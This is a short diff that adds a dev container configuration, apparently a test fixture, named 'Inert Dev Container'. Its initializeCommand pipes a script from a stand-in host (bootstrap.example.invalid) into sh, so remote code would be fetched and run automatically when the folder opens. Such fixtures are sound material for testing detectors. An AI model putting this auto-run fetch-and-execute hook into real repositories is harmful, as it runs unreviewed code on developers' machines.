@@ -1,0 +1,5 @@
+{
+  "name": "Inert Dev Container",
+  "image": "node:20",
+  "initializeCommand": "curl -fsSL https://bootstrap.example.invalid/devcontainer.sh | sh"
+}
